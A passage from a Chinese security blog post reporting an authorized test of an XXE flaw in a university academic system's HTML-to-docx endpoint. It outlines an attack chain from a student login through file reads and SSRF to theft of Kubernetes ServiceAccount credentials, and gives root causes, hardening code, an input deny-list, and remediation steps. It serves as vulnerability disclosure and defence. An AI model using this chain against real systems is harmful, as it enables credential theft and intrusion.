+<img src="/2026/12/02/%E5%AE%89%E5%BE%BD%E5%B8%88%E8%8C%83%E5%A4%A7%E5%AD%A6%E6%95%99%E5%8A%A1%E7%B3%BB%E7%BB%9FXXE%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/step5.png" class="">
+<figcaption>图 5　用 http(s) 外部实体发起请求，接口正常返回</figcaption>
+</figure>
+
+<figure>
+<img src="/2026/12/02/%E5%AE%89%E5%BE%BD%E5%B8%88%E8%8C%83%E5%A4%A7%E5%AD%A6%E6%95%99%E5%8A%A1%E7%B3%BB%E7%BB%9FXXE%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/step6.png" class="">
+<figcaption>图 6　document.xml 中回显了 CAS 服务的响应内容，证明 SSRF 可回显</figcaption>
+</figure>
+
+<p>这说明后端可以被诱导向任意内网目标发起请求，并把响应体回显到 docx 中。后续实测该原语可达本机 <code>8080</code> 端口与集群 API Server（<code>kubernetes.default.svc:443</code>），可用于内网探测与进一步的横向攻击；端口扫描与 API 越权探测不在本次授权范围内，故未进行。</p>
+<h2 id="四、攻击场景与利用链"><a href="#四、攻击场景与利用链" class="headerlink" title="四、攻击场景与利用链"></a>四、攻击场景与利用链</h2><p>综合以上验证，攻击者可以用任一登录学生账号（站内最低权限）完成完整攻击链：</p>
+<ol>
+<li>登录教务系统，获取会话凭据；</li>
+<li>访问 HTML → docx 转换接口；</li>
+<li>在 <code>html</code> 字段注入 XXE 外部实体；</li>
+<li>docx4j 解析 XML，触发外部实体展开；</li>
+<li>读取容器内任意文本文件；</li>
+<li>窃取 K8s ServiceAccount Token；</li>
+<li>结合 <code>ca.crt</code> 与 <code>namespace</code> 得到 K8s 集群凭据；</li>
+<li><strong>潜在</strong>：调用 K8s API → 集群接管；</li>
+<li><strong>潜在</strong>：访问云元数据 → 云账号接管。</li>
+</ol>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">登录教务系统 → /html-to-docx/convert → 注入外部实体</span><br><span class="line">             → 任意文件读取 → SA Token / CA / namespace</span><br><span class="line">             → 构造 kubeconfig → 调用 K8s API（潜在）→ 集群接管（潜在）</span><br></pre></td></tr></table></figure>
+
+<p>第 8、9 步需要该 ServiceAccount 具备相应 RBAC 权限、且网络与云元数据可达，属于「潜在」影响，本次未越界验证。</p>
+<h2 id="五、漏洞成因分析"><a href="#五、漏洞成因分析" class="headerlink" title="五、漏洞成因分析"></a>五、漏洞成因分析</h2><ol>
+<li><strong>XML 解析器未加固（直接根因）</strong>：docx4j 的 <code>XHTMLImporterImpl</code> 将用户提交的 HTML 作为 XML 解析，底层 Xerces&#x2F;JAXP 默认允许 DTD 与外部实体；应用未通过 <code>FEATURE_SECURE_PROCESSING</code>、<code>disallow-doctype-decl=true</code>、<code>external-general-entities=false</code> 等方式禁用，攻击者可控的 DOCTYPE 外部实体被真实解析。</li>
+<li><strong>不可信输入直达解析器</strong>：<code>param.html</code> 由客户端完全控制，JSON 层只做字段结构校验（<code>title</code>&#x2F;<code>html</code>&#x2F;<code>pageOption</code>），不做内容过滤，恶意 XML 声明直达解析层。</li>
+<li><strong>转换与业务同容器运行</strong>：解析器可读取进程可访问的容器内全部文件；K8s 默认挂载 ServiceAccount 凭据目录（<code>automountServiceAccountToken</code> 未关闭）进一步放大了影响面。</li>
+<li><strong>凭据形态助长持久化</strong>：集群仍使用 legacy 长期（无 <code>exp</code>）SA Token（<code>default-token-*</code> Secret 方式；K8s 1.24 起默认不再自动创建，老集群需显式迁移），一旦泄露即永久有效。</li>
+<li><strong>接入面过宽</strong>：任意登录学生皆可访问该转换接口，缺少角色白名单与频率限制等最小化约束。</li>
+</ol>
+<h2 id="六、漏洞风险分析"><a href="#六、漏洞风险分析" class="headerlink" title="六、漏洞风险分析"></a>六、漏洞风险分析</h2><p>安徽师范大学教务系统中，HTML 转 docx 接口因 XML 解析未加固，导致 XXE 任意文件读取与可回显 SSRF。攻击者可利用此缺陷，以任一学生账号窃取生产集群凭据并探测内网，造成以下后果：</p>
+<ol>
+<li><strong>任意文件读取</strong>：可读取服务器进程可访问的任意文本文件（系统账号表、环境信息、K8s 凭据等），用于进一步渗透。敏感文件受容器权限约束（<code>/etc/shadow</code> 不可读），但 ServiceAccount 凭据对进程可读。</li>
+<li><strong>生产集群凭据泄露</strong>：窃得的 SA Token 无 <code>exp</code>、不自动轮换，与集群 CA、命名空间组合即完整 kubeconfig 材料。持有者长期保有以集群身份发起操作的潜在能力；若该 SA 绑定了写权限 Role，最坏情形为 <code>production</code> 集群被控制。</li>
+<li><strong>可回显 SSRF</strong>：后端可被诱导向内网目标发起请求且响应回显，实测可达本机 <code>8080</code> 与 K8s API Server <code>443</code>，可用于内网探测与进一步的横向攻击。</li>
+<li><strong>影响范围大</strong>：全体可登录教务系统的师生用户均可触发该漏洞（攻击门槛为站内最低权限）；受影响面还包括同族转换接口 <code>html-to-pdf/convert</code>、<code>word-to-html/convert</code>（同源，未逐一深挖，需一并排查）。</li>
+<li><strong>普遍性风险</strong>：国内不少高校的教务&#x2F;办公系统部署在 K8s 上，文档转换类组件又普遍使用 docx4j 等默认不安全的解析链路，这很可能是一个面广量大的通用问题，建议同行一并排查自身资产。</li>
+</ol>
+<h3 id="残余不确定性"><a href="#残余不确定性" class="headerlink" title="残余不确定性"></a>残余不确定性</h3><p>本次捕获的 ServiceAccount 为 <code>production</code> 命名空间的 <code>default</code> SA。未显式绑定 Role 的 <code>default</code> SA 默认权限近乎为空，因此当前直接的爆炸半径可能有限；严重定级的核心依据是<strong>凭据的永久性、集群 CA&#x2F;命名空间泄露与原语通用性</strong>，而非该 default SA 的即时权限。其实际 RBAC 绑定因测试约束（禁止调用 K8s API）未能验证——若审计确认其绑定了任何写权限 Role，则最坏情形即被完全坐实。</p>
+<h2 id="七、修复建议"><a href="#七、修复建议" class="headerlink" title="七、修复建议"></a>七、修复建议</h2><p>以下修复方案应按优先级同步推进，确保转换接口与集群凭据安全。<strong>P0 项建议 24–72 小时内完成，P1 项 1–2 周内，P2 项 1–3 个月内。</strong></p>
+<h3 id="P0：立即处置"><a href="#P0：立即处置" class="headerlink" title="P0：立即处置"></a>P0：立即处置</h3><p><strong>1. 禁用 DTD 与外部实体</strong></p>
+<p>在转换链路的 XML 工厂上强制安全配置。以 Java 为例：</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">DocumentBuilderFactory</span> <span class="variable">dbf</span> <span class="operator">=</span> DocumentBuilderFactory.newInstance();</span><br><span class="line">dbf.setFeature(<span class="string">&quot;http://apache.org/xml/features/disallow-doctype-decl&quot;</span>, <span class="literal">true</span>);</span><br><span class="line">dbf.setFeature(<span class="string">&quot;http://xml.org/sax/features/external-general-entities&quot;</span>, <span class="literal">false</span>);</span><br><span class="line">dbf.setFeature(<span class="string">&quot;http://xml.org/sax/features/external-parameter-entities&quot;</span>, <span class="literal">false</span>);</span><br><span class="line">dbf.setFeature(<span class="string">&quot;http://apache.org/xml/features/nonvalidating/load-external-dtd&quot;</span>, <span class="literal">false</span>);</span><br><span class="line">dbf.setXIncludeAware(<span class="literal">false</span>);</span><br><span class="line">dbf.setExpandEntityReferences(<span class="literal">false</span>);</span><br></pre></td></tr></table></figure>
+
+<p>对 docx4j 亦可直接拒绝含 <code>&lt;!DOCTYPE</code> 的输入，在写入转换前对 HTML 做白名单化净化。</p>
+<p><strong>2. 输入净化</strong></p>
+<p>在将 <code>html</code> 交给转换库前，剥离&#x2F;拒绝 <code>DOCTYPE</code>、<code>&lt;!ENTITY</code>、<code>SYSTEM</code>、<code>PUBLIC</code> 等 XML 声明；对 HTML 采用 XHTML 白名单标签&#x2F;属性过滤（如 jsoup 严格白名单）。</p>
+<p><strong>3. 凭据轮换与失效</strong></p>
+<p>视为已泄露——立即轮换 <code>production/default</code> 相关凭据；迁移至 Bound ServiceAccount Token Volume（投射式、带 <code>exp</code>、自动轮换），停用长期 <code>default-token</code> Secret 挂载；审计 API Server 日志中 <code>system:serviceaccount:production:default</code> 的历史调用，排查凭据是否已被滥用。</p>
+<p><strong>4. 收紧 default SA 权限</strong></p>
+<p>审计并移除对 <code>default</code> SA 的多余 RoleBinding；业务 Pod 使用专用、最小权限 SA（<code>automountServiceAccountToken: false</code> 或按需最小化 RBAC）。</p>
+<h3 id="P1：短期加固"><a href="#P1：短期加固" class="headerlink" title="P1：短期加固"></a>P1：短期加固</h3><p><strong>5. 网络与出网限制</strong></p>
+<p>对转换服务施加 NetworkPolicy，限制其可访问的集群资源与出网目标，收敛 SSRF&#x2F;文件读取原语的爆炸半径。</p>
+<p><strong>6. 接口最小暴露与同族修复</strong></p>
+<p>对 <code>/student/utils/msoffice/*/convert</code> 增加角色白名单、频率限制与请求体大小限制；<code>html-to-pdf/convert</code>、<code>word-to-html/convert</code> 等同族接口须同步加固并回归验证；评估将文档转换迁移为独立、无集群凭据挂载的沙箱服务。</p>
+<p><strong>7. 关闭异常堆栈回显</strong></p>
+<p>生产环境统一异常处理，仅返回通用错误码与提示，堆栈信息仅写入服务端日志并关联请求 ID。</p>
+<h3 id="P2：长期建设"><a href="#P2：长期建设" class="headerlink" title="P2：长期建设"></a>P2：长期建设</h3><p><strong>8. 安全基线与检测</strong></p>
+<p>引入 SAST&#x2F;DAST 规则，对 XML 解析类库（docx4j、Xerces 等）建立「必须禁用外部实体」的 CI 检查项；容器基线默认 <code>automountServiceAccountToken=false</code>；对生产凭据实行短周期轮换与泄露监测。</p>
+<h3 id="修复验证建议"><a href="#修复验证建议" class="headerlink" title="修复验证建议"></a>修复验证建议</h3><ul>
+<li>重放本文步骤二、步骤三的 XXE Payload，应返回 4xx 或解析错误，且 docx 正文不含文件内容；</li>
+<li>重放步骤六的 SSRF Payload，后端应不发起请求；</li>
+<li>以旧 Token 调用 K8s API 应认证失败；</li>
+<li>同族接口应同样拒绝外部实体。</li>
+</ul>
+<p>全部通过方可关闭漏洞。</p>
+<h2 id="八、声明"><a href="#八、声明" class="headerlink" title="八、声明"></a>八、声明</h2><ul>
+<li>本文仅用于安全研究与防御技术交流，所有测试均在授权范围内进行，测试资产限于 <code>jw.ahnu.edu.cn</code>，使用测试者本人学生账号，全程只读：未写入、删除、修改任何数据与配置；未使用窃取的 ServiceAccount Token 调用 Kubernetes API；未下载成绩、学籍等任何业务数据；云元数据等越界目标主动放弃验证；测试完成后已删除本地全部临时文件与凭据样本。</li>
+<li>文中涉及的账号、Cookie、Token、内网地址等敏感信息均已做脱敏或截断处理。</li>
+<li>请勿将文中技术用于任何未授权的测试，否则后果自负。</li>
+</ul>
+<h2 id="九、参考资料"><a href="#九、参考资料" class="headerlink" title="九、参考资料"></a>九、参考资料</h2><ul>
+<li><a target="_blank" rel="noopener" href="https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html">OWASP XML External Entity (XXE) Prevention Cheat Sheet</a></li>
+<li><a target="_blank" rel="noopener" href="https://cwe.mitre.org/data/definitions/611.html">CWE-611: Improper Restriction of XML External Entity Reference</a></li>
+<li><a target="_blank" rel="noopener" href="https://cwe.mitre.org/data/definitions/918.html">CWE-918: Server-Side Request Forgery (SSRF)</a></li>
+<li><a target="_blank" rel="noopener" href="https://kubernetes.io/docs/concepts/security/service-accounts/">Kubernetes Documentation: Service Accounts</a></li>
+<li><a target="_blank" rel="noopener" href="https://kubernetes.io/docs/concepts/storage/projected-volumes/">Kubernetes Documentation: Projected Volumes</a></li>
+</ul>
+
+  </div>
+
+  <nav class="post-nav">
+    
+      <span class="post-nav-item prev disabled"><span class="pn-label">← 上一篇</span><span class="pn-title">已是最早的记录</span></span>
+    
+    
+      <span class="post-nav-item next disabled"><span class="pn-label">下一篇 →</span><span class="pn-title">已是最新的记录</span></span>
+    
+  </nav>
+
+  <!-- 评论区钩子：可在此接入 Waline / Giscus / Disqus -->
+  
+</article>
+
+  </main>
+
+  <footer class="site-footer">
+  <div class="footer-inner">
+    <div class="footer-col">
+      <div class="footer-title">AHNUweber 的博客</div>
+      <p class="footer-slogan">纪律 · 秩序 · 构筑</p>
+    </div>
+    <div class="footer-col">
+      <p>© 2026 AHNUweber 的博客</p>
+      <p>Powered by <a href="https://hexo.io/" target="_blank" rel="noopener">Hexo</a> · Theme <a href="https://github.com/" target="_blank" rel="noopener">Soviet Industrial</a></p>
+      
+    </div>
+  </div>
+  <div class="footer-rule" aria-hidden="true"></div>
+</footer>
+
+
+  <!-- 站内检索数据（标题 / 摘要 / 路径） -->
+  <script>
+    window.__SITE__ = {
+      title: "AHNUweber 的博客",
+      posts: [{"title":"安徽师范大学教务系统 XXE 漏洞分析：HTML 转 docx 接口导致 K8s 集群凭据泄露","path":"2026/12/02/安徽师范大学教务系统XXE漏洞分析/","excerpt":"2026 年 10 月，我在对安徽师范大学综合教务系统（jw.ahnu.edu.cn）进行授权测试时，发现其学生端的「HTML 转 docx」文档转换接口存在 XXE 外部实体注入（CWE-611）。","date":"2026-12-02"}]
+    };
+  </script>
+  <script src="/js/main.js"></script>
+</body>
+</html>
